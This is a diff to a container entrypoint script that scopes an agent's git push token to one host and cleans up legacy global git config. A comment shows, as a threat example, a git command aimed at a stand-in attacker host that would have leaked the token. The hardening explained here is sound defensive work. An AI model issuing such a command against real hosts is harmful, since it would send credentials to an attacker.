@@ -147,23 +147,76 @@ if [ "$(id -u)" = "0" ]; then
     # Design mode: the agent commits and (optionally) pushes in /workspace/app,
     # so it needs a commit identity and — when a PAT is provided — credentials.
     #
-    # The credential helper reads DESIGN_GIT_TOKEN from the environment at git
-    # run time; single quotes below are load-bearing so nothing expands here
-    # and the token is never written to disk. The token being agent-readable is
-    # not an oversight: the agent is the one pushing, and it shares a uid with
-    # the bridge anyway (see the BRIDGE_TOKEN digest dance above for the
-    # variable this does NOT apply to). Scope the PAT, not the plumbing.
+    # All of it goes in a file THIS SCRIPT OWNS COMPLETELY, pulled in by a
+    # single include line, rather than straight into ~/.gitconfig. Two reasons,
+    # both of which the obvious `git config --global` version got wrong:
     #
-    # safe.directory covers the case where the volume's ownership predates the
-    # chown above or the clone was made by a different uid.
+    #   1. It is removed when the container next boots in chat mode.
+    #      ~/.gitconfig sits on the agent-home volume and outlives the
+    #      container, so config written by a design boot used to survive into a
+    #      chat boot: a credential helper that answered every auth prompt with
+    #      an empty password (a confusing 401 loop rather than a clean
+    #      prompts-disabled failure), a commit identity nobody asked for, and a
+    #      safe.directory entry that gained a duplicate on every design boot.
+    #      A missing include path is silently ignored by git, so deleting the
+    #      file is a complete uninstall.
+    #
+    #   2. It scopes the PAT to ONE host. A global credential.helper is offered
+    #      to ANY https server that issues an auth challenge, so a typo'd or
+    #      attacker-supplied clone URL — or a stray
+    #      `git ls-remote https://attacker.example/x.git` — would have git hand
+    #      DESIGN_GIT_TOKEN straight to it, with the agent never needing to read
+    #      the variable at all. Scoped, git does not invoke the helper for any
+    #      other host. Verified both directions before this was written.
+    #
+    # The token itself is still never written to disk: the helper is a shell
+    # snippet that reads DESIGN_GIT_TOKEN from the environment when git runs
+    # it. Its readability BY THE AGENT is deliberate — the agent is the one
+    # pushing, and it shares a uid with the bridge regardless (see the
+    # BRIDGE_TOKEN digest dance above for the variable this does not apply to).
+    design_gitconfig="$home/.gitconfig-design"
+    rm -f "$design_gitconfig"
+
+    # Clean up config an EARLIER version of this script wrote straight into
+    # ~/.gitconfig, which lives on a volume and so outlives every container.
+    # Without this, a machine that ever ran that version keeps a credential
+    # helper answering with an empty password (a 401 loop in place of a clean
+    # prompts-disabled failure) and a safe.directory entry that gained a
+    # duplicate per boot — the file above only governs what THIS version adds.
+    #
+    # `--unset-all <name> <value-regex>` touches only values this project
+    # provably authored: the helper by the variable it interpolates, the path
+    # by the exact clone directory, the identity by the defaults that shipped.
+    # Anything a human set by hand does not match and stays. Exit 5 ("nothing
+    # to unset") is the normal case, hence the `|| true`.
+    legacy_unset() {
+        gosu "$SANDBOX_USER" env HOME="$home" \
+            git config --global --unset-all "$1" "$2" 2>/dev/null || true
+    }
+    legacy_unset credential.helper 'DESIGN_GIT_TOKEN'
+    legacy_unset safe.directory '^/workspace/app$'
+    legacy_unset user.name '^Seal Design Agent$'
+    legacy_unset user.email '^seal-agent@localhost$'
+
     if [ "${ENABLE_DESIGN:-0}" = "1" ]; then
-        gosu "$SANDBOX_USER" env HOME="$home" git config --global user.name "${DESIGN_GIT_NAME:-Seal Design Agent}" || true
-        gosu "$SANDBOX_USER" env HOME="$home" git config --global user.email "${DESIGN_GIT_EMAIL:-seal-agent@localhost}" || true
-        gosu "$SANDBOX_USER" env HOME="$home" git config --global --add safe.directory /workspace/app || true
-        if [ -n "${DESIGN_GIT_TOKEN:-}" ]; then
-            gosu "$SANDBOX_USER" env HOME="$home" git config --global credential.helper \
-                '!f(){ echo username=x-access-token; echo "password=$DESIGN_GIT_TOKEN"; };f' || true
-        fi
+        {
+            printf '[user]\n\tname = %s\n\temail = %s\n' \
+                "${DESIGN_GIT_NAME:-Seal Design Agent}" \
+                "${DESIGN_GIT_EMAIL:-seal-agent@localhost}"
+            # Covers a clone volume whose ownership predates the chown above,
+            # or a working copy left by a differently-numbered uid.
+            printf '[safe]\n\tdirectory = /workspace/app\n'
+            if [ -n "${DESIGN_GIT_TOKEN:-}" ]; then
+                printf '[credential "https://%s"]\n' "${DESIGN_GIT_HOST:-github.com}"
+                printf '\thelper = "!f(){ echo username=x-access-token; echo \\"password=$DESIGN_GIT_TOKEN\\"; };f"\n'
+            fi
+        } > "$design_gitconfig"
+        chown "$SANDBOX_USER" "$design_gitconfig" 2>/dev/null || true
+
+        # --replace-all, so this stays exactly one line no matter how many
+        # times the container is recreated.
+        gosu "$SANDBOX_USER" env HOME="$home" \
+            git config --global --replace-all include.path "$design_gitconfig" || true
     fi
 
     exec gosu "$SANDBOX_USER" "$@"
